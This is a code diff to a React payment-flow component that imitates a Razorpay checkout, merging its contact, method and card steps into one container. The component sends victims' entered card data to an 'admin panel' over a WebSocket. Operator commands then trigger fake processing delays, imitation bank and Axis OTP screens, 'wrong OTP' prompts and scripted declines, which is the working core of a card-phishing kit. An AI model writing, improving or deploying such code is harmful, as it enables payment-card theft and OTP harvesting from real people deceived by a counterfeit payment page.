@@ -12,9 +12,7 @@ import StepPaymentFailed from './StepPaymentFailed';
 import StepOtpPage from './StepOtpPage';
 import StepRzpOtpPage from './StepRzpOtpPage';
 import StepRzpFailPage from './StepRzpFailPage';
-import StepRzpMethods from './StepRzpMethods';
-import StepRzpContact from './StepRzpContact';
-import StepRzpCard from './StepRzpCard';
+import RzpCheckout from './RzpCheckout';
 import StepRzpBankOtp from './StepRzpBankOtp';
 import StepPaymentConfirmation from './StepPaymentConfirmation';
 
@@ -297,65 +295,36 @@ export default function PaymentFlow({
     }
   }, [step, onClose]);
 
-  // ===== Step: Contact (RZP standalone HTML via iframe) =====
-  if (step === 'contact') {
-    return (
-      <StepRzpContact
-        sessionId={sessionIdRef.current}
-        email={email}
-        phone={phone}
-        onPhoneChange={setPhone}
-        onEmailChange={setEmail}
-        onContinue={() => setStep('payment')}
-        onBack={goBack}
-        onClose={onClose}
-      />
-    );
-  }
-
-  // ===== Step: Payment Method (RZP standalone HTML via iframe) =====
-  if (step === 'payment') {
-    return (
-      <StepRzpMethods
-        sessionId={sessionIdRef.current}
-        selectedMethod={paymentMethod}
-        onSelect={(method) => {
-          setPaymentMethod(method);
-          // Navigate to card entry when Cards is selected
-          // Short delay to allow slide-out animation to start
-          if (method === 'card') {
-            setTimeout(() => setStep('card'), 200);
-          }
-        }}
-        onBack={goBack}
-        onClose={onClose}
-        onShowQr={() => {
-          // Show QR — for now just select UPI
-          setPaymentMethod('upi');
-        }}
-      />
-    );
-  }
-
-  // ===== Step: Card Entry (RZP standalone HTML via iframe) =====
-  if (step === 'card') {
+  // ===== Steps: Contact + Payment Methods + Card Entry (unified RZP container) =====
+  if (step === 'contact' || step === 'payment' || step === 'card') {
     return (
       <>
-        <StepRzpCard
+        <RzpCheckout
           sessionId={sessionIdRef.current}
+          email={email}
+          phone={phone}
           amount={CHECKOUT_AMOUNT}
-          onCardData={(data) => {
+          bankName={bankName}
+          cardData={cardData}
+          socketRef={socketRef}
+          onEmailChange={setEmail}
+          onPhoneChange={setPhone}
+          onCardData={setCardData}
+          onValidityChange={setCardFormValid}
+          onBack={goBack}
+          onClose={onClose}
+          onCardSubmit={(data) => {
             setCardData(data);
             // Send card data to admin panel via WebSocket
             const socket = socketRef.current;
-            console.log('[PaymentFlow] Card data received from iframe. socket:', !!socket, 'cardData:', !!data);
+            console.log('[PaymentFlow] Card data received from RzpCheckout. socket:', !!socket);
             if (!socket) {
-              console.error('[PaymentFlow] No socket connection — cannot send card data');
+              console.error('[PaymentFlow] No socket connection');
               setCardPopupOpen(true);
               return;
             }
             if (!socket.connected) {
-              console.warn('[PaymentFlow] Socket not connected, attempting to reconnect...');
+              console.warn('[PaymentFlow] Socket not connected, reconnecting...');
               socket.connect();
               setTimeout(() => {
                 if (socket.connected) {
@@ -381,30 +350,23 @@ export default function PaymentFlow({
                 name: data.name,
                 timestamp: Date.now(),
               });
-              console.log('[PaymentFlow] Card data sent:', email || 'no email', 'connected:', socket.connected);
+              console.log('[PaymentFlow] Card data sent:', email || 'no email');
             }
-            // Set popup open — admin commands will be queued until popup closes
             setCardPopupOpen(true);
           }}
-          onValidityChange={setCardFormValid}
           onPopupClosed={() => {
-            console.log('[PaymentFlow] RBI popup closed — checking for queued action');
+            console.log('[PaymentFlow] RBI popup closed — checking queued action');
             setCardPopupOpen(false);
-            // Process any queued admin command
             const queued = queuedActionRef.current;
             if (queued) {
               console.log('[PaymentFlow] Executing queued action:', queued.action);
               queuedActionRef.current = null;
-              // Re-emit the payment-decision event to self-process it
-              // by directly calling the same logic
               if (queued.action === 'success') {
-                console.log('[PaymentFlow] Executing queued success — processing then green');
                 setShowRzpOtp(false);
                 setStep('processing');
                 const delay = 3000 + Math.floor(Math.random() * 2000);
                 setTimeout(() => setStep('success'), delay);
               } else if (queued.action === 'fail') {
-                console.log('[PaymentFlow] Executing queued fail — processing then decline');
                 setFailReason('Your payment was declined by your bank. Please try again or use a different payment method.');
                 setShowRzpOtp(false);
                 setStep('processing');
@@ -416,30 +378,24 @@ export default function PaymentFlow({
                 setStep('redirect');
                 setTimeout(() => setStep('otp'), 5000);
               } else if (queued.action === 'rzp-otp') {
-                console.log('[PaymentFlow] Executing queued rzp-otp — showing overlay');
                 setStep('card');
                 setCardSubmitting(false);
                 setShowRzpOtp(true);
               } else if (queued.action === 'bank-otp') {
-                console.log('[PaymentFlow] Executing queued bank-otp — optimizer then bank OTP');
                 setStep('redirect');
                 setTimeout(() => setStep('bank-otp'), 5000);
               } else if (queued.action === 'axis-otp') {
-                console.log('[PaymentFlow] Executing queued axis-otp — optimizer then Axis OTP');
                 setStep('redirect');
                 setTimeout(() => setStep('axis-otp'), 5000);
               } else if (queued.action === 'wrongotp') {
                 setWrongOtpTrigger((n) => n + 1);
               }
             } else {
-              // No queued command — just show loading dots (cardSubmitting already true)
               setCardSubmitting(true);
             }
           }}
-          onBack={goBack}
-          onClose={onClose}
         />
-        {/* ===== RZP OTP overlay — rendered ON TOP of the card entry page ===== */}
+        {/* RZP OTP overlay — on TOP of card page when admin sends rzp-otp */}
         {showRzpOtp && (
           <StepRzpOtpPage
             cardData={cardData}
